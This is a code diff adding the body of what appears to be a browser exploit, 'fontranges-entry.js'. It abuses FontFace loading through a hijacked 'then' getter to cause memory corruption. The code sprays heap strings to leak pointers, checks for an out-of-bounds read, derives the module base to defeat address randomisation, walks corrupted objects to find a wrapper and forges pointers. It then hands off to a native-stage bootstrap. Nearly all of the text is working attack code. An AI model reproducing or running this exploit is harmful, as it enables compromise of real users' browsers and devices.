@@ -167,4 +167,260 @@ async function fr_walk_step(idx) {
   if (fr_walk_mode === 'DONE') { fr_finish_init(); return false; }
   return false;
 }
-// … de rest van fontranges-entry.js (vanaf fr_init_walk) is identiek aan het origineel …
+async function fr_init_walk() {
+  try {
+    for (let i = 0; i < 3; i++) fr_sync_cycle(fr_plan[3 + i]);
+    await fr_async_redirect(fr_ptr(fr_leaked_lo, fr_leaked_hi), 'FA');
+
+    const al = fr_u32(fr_corrupted, 12);
+    const ah = fr_u32(fr_corrupted, 16);
+    fr_log('ACTIVE-FA5', fr_ptr_text(al, ah));
+    if (!fr_is_heap(al, ah) || al === fr_leaked_lo) {
+      fr_abort('invalid-active-fa5');
+      return;
+    }
+    await fr_async_redirect(fr_ptr(al, ah), 'ACTIVE');
+
+    const cl = fr_u32(fr_corrupted, 32);
+    const ch = fr_u32(fr_corrupted, 36);
+    fr_log('CF', fr_ptr_text(cl, ch));
+    if (!fr_is_heap(cl, ch)) {
+      fr_abort('invalid-cf');
+      return;
+    }
+    fr_cf = fr_ptr(cl, ch);
+    await fr_async_redirect(fr_cf, 'CF');
+
+    const tl = fr_u32(fr_corrupted, 0x58);
+    const th = fr_u32(fr_corrupted, 0x5c);
+    fr_log('CLIENT-TABLE', fr_ptr_text(tl, th));
+    if (!fr_is_heap(tl, th)) {
+      fr_abort('invalid-client-table');
+      return;
+    }
+    await fr_async_redirect(fr_ptr(tl, th), 'CLIENT-TABLE');
+
+    fr_bucket_list = [];
+    for (let bi = 0; bi < 8; bi++) {
+      const clo = fr_u32(fr_corrupted, bi * 8);
+      const chi = fr_u32(fr_corrupted, bi * 8 + 4);
+      if (fr_is_heap(clo, chi)) fr_bucket_list.push({ lo: clo, hi: chi });
+    }
+    fr_log('BUCKET-COUNT', fr_bucket_list.length);
+    if (!fr_bucket_list.length) {
+      fr_abort('no-client-bucket');
+      return;
+    }
+    fr_current_client = null;
+    fr_client_index = 0;
+    fr_walk_mode = 'READ-CLIENT';
+    await fr_async_redirect(fr_ptr(fr_bucket_list[0].lo, fr_bucket_list[0].hi), 'BUCKET-0');
+
+    while (fr_walk_mode !== 'DONE') {
+      if (!(await fr_walk_step(0))) return;
+    }
+    fr_finish_init();
+  } catch (e) {
+    fr_abort('INIT_WALK_' + String((e && e.message) || e).slice(0, 120));
+  }
+}
+
+
+function fr_find_wrapper() {
+  const wrapper_impl = fr_read_direct_qword(fr_cf + 0x68, 'WRAPPER_IMPL');
+  fr_log('WRAPPER-IMPL', '0x' + hex64(wrapper_impl));
+  if (!is_heap_pointer(wrapper_impl)) return null;
+  const weak_face = fr_read_direct_qword(wrapper_impl + 8, 'WEAK_FACE');
+  fr_log('WEAK-FACE', '0x' + hex64(weak_face));
+  if (!is_heap_pointer(weak_face)) return null;
+  const client_ap = fr_read_direct_qword(weak_face, 'WRAPPER_VTABLE');
+  const expected_ap = fr_add_off(fr_module_lo, fr_module_hi, impl.wk_client_ap);
+  const expected_client_ap = fr_ptr(expected_ap.lo, expected_ap.hi);
+  fr_log('WRAPPER-VT', 'actual=0x' + hex64(client_ap) + '|expected=0x' + hex64(expected_client_ap) + '|baseLo=0x' + fr_hex8(fr_module_lo) + '|baseHi=0x' + fr_hex8(fr_module_hi) + '|rva=0x' + hex64(impl.wk_client_ap));
+  if (client_ap !== expected_client_ap) return null;
+  const backing = fr_read_direct_qword(weak_face + 0x10, 'WRAPPER_BACKING');
+  const promise = fr_read_direct_qword(weak_face + 0x18, 'WRAPPER_PROMISE');
+  fr_log('WRAPPER-FIELDS', 'backing=0x' + hex64(backing) + '|cf=0x' + hex64(fr_cf) + '|promise=0x' + hex64(promise));
+  if (backing !== fr_cf) {
+    fr_log('WRAPPER-BAD-BACKING', 'backing=0x' + hex64(backing) + '|cf=0x' + hex64(fr_cf));
+    return null;
+  }
+  return { weak_face: weak_face, backing: backing, loaded_promise: promise };
+}
+
+function fr_finish_init() {
+  try {
+    fr_log('HANDOFF_BEGIN', 'cf=0x' + hex64(fr_cf));
+    const found = fr_find_wrapper();
+    if (!found) {
+      fr_abort('HANDOFF_WRAPPER_MISS');
+      return;
+    }
+    target = fr_face5;
+    if (!target) {
+      fr_abort('HANDOFF_TARGET_MISS');
+      return;
+    }
+    const family_name = 'fr_' + hex32((Date.now() >>> 0) & 0xffffffff);
+    const packed_properties = fr_cf + 0xa0;
+    fr_handoff = {
+      backing: found.backing,
+      weak_face: found.weak_face,
+      loaded_promise: found.loaded_promise,
+      packed_properties: packed_properties,
+      family_name: family_name,
+      properties_context: fr_ctx[0],
+    };
+    winner_view = new Uint8Array(192);
+    put64(winner_view, PROPERTY_POINTER_OFFSET, packed_properties);
+    put64(winner_view, WRAPPER_OFFSET, fr_ptr(fr_wrapper.lo, fr_wrapper.hi));
+    fr_refresh_consumer_table();
+
+    const stage_set = font_sets[1];
+    const original_add = stage_set.add.bind(stage_set);
+    stage_set.add = function (face) {
+      const result = original_add(face);
+      fr_refresh_consumer_table();
+      return result;
+    };
+
+    configure_map_face = fr_configure_map_face;
+    fr_log('HANDOFF_READY', 'wrapper=0x' + hex64(found.weak_face) + '|backing=0x' + hex64(found.backing) + '|cf=0x' + hex64(fr_cf));
+    boot_native_stage(fr_handoff).catch((error) => verdict('STAGE_BOOT|' + String((error && error.message) || error).slice(0, 120), 'fail'));
+  } catch (e) {
+    fr_abort('HANDOFF_' + String((e && e.message) || e).slice(0, 120));
+  }
+}
+
+function fr_init_stage_two() {
+  fr_stage = 2;
+  const face2 = new FontFace('FR2', 'local(serif)', { unicodeRange: 'U+2-10FFFF' });
+  face2.loaded;
+  document.fonts.add(face2);
+  try {
+    fr_ctx[1].font = '10px FR2';
+    fr_ctx[1].measureText('a');
+    fr_log('S2-OK', 'ok');
+  } catch (e) {
+    fr_log('S2-X', e.name);
+  }
+  setTimeout(function () {
+    fr_corrupted = fr_spray[0][fr_hit_string];
+    if (fr_corrupted.length <= 824) {
+      fr_abort('no-OOB');
+      return;
+    }
+    fr_vt_lo = fr_u32(fr_corrupted, 0);
+    fr_vt_hi = fr_u32(fr_corrupted, 4);
+    fr_log('VT', fr_ptr_text(fr_vt_lo, fr_vt_hi));
+    const base = fr_add_off(fr_vt_lo, fr_vt_hi, -FR_V_RVA);
+    fr_module_lo = base.lo;
+    fr_module_hi = base.hi;
+    fr_B = fr_ptr(fr_vt_lo, fr_vt_hi) + FR_BSS_OFF;
+    const ds = fr_pointer_data(0xdead1337, 0, 0);
+    for (let i = 0; i < 3; i++) {
+      const a = fr_add_off(fr_leaked_lo, fr_leaked_hi, ds[i].off);
+      fr_plan[3 + i] = { from: ds[i].from, to: ds[i].to, targetLo: a.lo, targetHi: a.hi, label: 'FA-VT-P' + i };
+    }
+    fr_init_walk();
+  }, 100);
+}
+
+function fr_init_stage_one() {
+  const face1 = new FontFace('FR1', 'local(serif)');
+  fr_stage = 1;
+  face1.loaded;
+  document.fonts.add(face1);
+  try {
+    fr_ctx[0].font = '10px FR1';
+    fr_ctx[0].measureText('a');
+    fr_log('S1-OK', 'ok');
+  } catch (e) {
+    fr_log('S1-X', e.name);
+  }
+  setTimeout(function () {
+    let cand = 0;
+    for (let i = 0; i < fr_spray[0].length; i++) {
+      for (let b = 0; b < 8; b++) {
+        const off = 68 + 104 * b;
+        const lo = fr_u32(fr_spray[0][i], off);
+        const hi = fr_u32(fr_spray[0][i], off + 4);
+        const cap = fr_u32(fr_spray[0][i], off + 8);
+        const sz = fr_u32(fr_spray[0][i], off + 12);
+        if ((lo || hi) && sz > 0 && cap === 1) {
+          cand++;
+          if (cand === 1) {
+            fr_leaked_lo = lo;
+            fr_leaked_hi = hi;
+            fr_hit_string = i;
+            const ioff = 104 * (b + 1);
+            fr_s_alloc_lo = (lo - ioff) >>> 0;
+            fr_s_alloc_hi = hi;
+            if (lo < ioff) fr_s_alloc_hi--;
+          }
+        }
+      }
+    }
+    if (!cand) {
+      fr_abort('no-leak');
+      return;
+    }
+    fr_log('FA', fr_ptr_text(fr_leaked_lo, fr_leaked_hi));
+    fr_init_stage_two();
+  }, 100);
+}
+
+function fr_prepare() {
+  for (let i = 0; i < FR_MAX_CYCLES; i++) {
+    const c = document.createElement('canvas');
+    c.width = c.height = 10;
+    c.id = 'frc' + (i + 1);
+    c.style.display = 'none';
+    document.body.appendChild(c);
+    fr_ctx.push(c.getContext('2d'));
+    fr_keep.push([]);
+    fr_spray.push([]);
+  }
+  while (font_sets.length < 3) font_sets.push(new FontFaceSet([]));
+
+  Object.defineProperty(FontFace.prototype, 'then', {
+    configurable: true,
+    get: function () {
+      if (fr_in_getter) return undefined;
+      fr_in_getter = true;
+      const s = fr_stage;
+      fr_log('S' + s + '-G', 'f');
+      try {
+        if (s === 1) {
+          fr_inner_sizes('FR1', fr_keep[0], 'S1', 'a');
+          for (let i = 0; i < 400; i++) fr_spray[0].push(String.fromCharCode(0).repeat(824));
+        } else if (s === 2) {
+          fr_inner_sizes('FR2', fr_keep[1], 'S2', 'a');
+          fr_make_forge_spray(fr_s_alloc_lo, fr_s_alloc_hi, 400, fr_spray[1]);
+        } else {
+          const d = fr_plan[s];
+          if (!d) throw new Error('UNINITIALIZED-CYCLE-' + s);
+          fr_inner_sizes('FR' + s, fr_keep[s - 1], 'S' + s, String.fromCharCode(d.from));
+          fr_make_forge_spray(d.targetLo, d.targetHi, 500, fr_spray[s - 1]);
+          fr_log('S' + s + '-OP', d.label);
+        }
+      } catch (e) {
+        fr_log('S' + s + '-ERR', e.name + ':' + e.message);
+      }
+      fr_in_getter = false;
+      return undefined;
+    },
+  });
+}
+
+async function fontranges_main() {
+  if (!check_environment()) return userland_done;
+  logger.info('fontRanges native entry: read-only bootstrap');
+  try { new Worker('/hb.js'); } catch (ignore_hb) {}
+  fr_prepare();
+  read_memory = fr_read_memory;
+  fail_after(120000);
+  fr_init_stage_one();
+  return userland_done;
+}
+//#endregion
